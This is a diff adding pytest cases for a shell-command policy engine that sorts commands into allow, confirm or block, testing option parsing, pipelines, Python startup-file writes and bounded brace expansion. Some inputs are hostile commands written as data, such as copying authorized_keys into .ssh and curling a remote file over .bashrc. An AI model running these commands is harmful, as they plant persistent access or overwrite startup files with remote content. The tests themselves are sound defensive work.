@@ -1554,3 +1554,45 @@ def test_alternative_readings_are_resolved_in_bounded_work(home):
     assert run(pol, "env " + "--x -S -i " * 40 + "reboot", cwd=str(home)) == "block"
     assert run(pol, "env " + "-S x " * 3000 + "true", cwd=str(home)) == "confirm"
     assert time.monotonic() - started < 5
+
+
+@pytest.mark.parametrize("policy,shell,want", [
+    ("allow", "file go", "confirm"),                                 # ~/go holds ~/go/bin
+    ("default", "telinit -t 6 q", "confirm"),                        # 6 is the timeout's value
+    ("allow", "telinit -t 5 0", "block"),
+    ("default", "ls -l tools/pkexec", "allow"),                      # an operand, not the command run
+    ("default", "ls runs/run0", "allow"),
+    ("default", "curl https://example.org/data | wc -c; python3 < check.py", "confirm"),   # separate pipelines
+    ("default", "curl --version | head -1; python3 --version", "confirm"),
+    ("allow", "cp -afvt.ssh stage/authorized_keys", "block"),        # -a -f -v -t .ssh
+    ("allow", "curl -fsSLo.bashrc http://example.com/x", "confirm"),
+])
+def test_each_word_is_read_in_its_own_role(home, policy, shell, want):
+    (home / "go" / "bin").mkdir(parents=True)
+    (home / "tools").mkdir()
+    (home / "tools" / "pkexec").write_text("")
+    (home / "runs" / "run0").mkdir(parents=True)
+    pol = policy_module.Policy.from_dict({"default_shell_action": policy} if policy == "allow" else {},
+                                         home=str(home))
+    assert run(pol, shell, cwd=str(home)) == want, shell
+
+
+def test_only_python_s_startup_modules_and_a_venv_s_own_files_are_special(lpol, home):
+    (home / "proj").mkdir()
+    (home / "proj" / "pyvenv.cfg").write_text("home = /usr/bin\n")
+    for name, want in (("docs/sitecustomize.md", "allow"), ("docs/sitecustomize.cpython-311-x86_64-linux-gnu.so",
+                                                            "block"),
+                       ("proj/src/app.py", "allow"), ("proj/lib/python3.11/x.txt", "confirm"),
+                       ("proj/pyvenv.cfg", "confirm")):
+        params = {"path": str(home / name), "data_b64": "eA==", "create_parents": True}
+        assert layer1(lpol, "file.write", params) == want, name
+
+
+def test_brace_scans_are_bounded(home):
+    import time
+
+    pol = policy_module.Policy.from_dict({}, home=str(home))
+    started = time.monotonic()
+    assert run(pol, "echo " + "{1..1}" * 2700, cwd=str(home)) == "confirm"
+    assert run(pol, "eval " * 5 + "echo " + "{1..1}" * 2600, cwd=str(home)) == "confirm"
+    assert time.monotonic() - started < 5
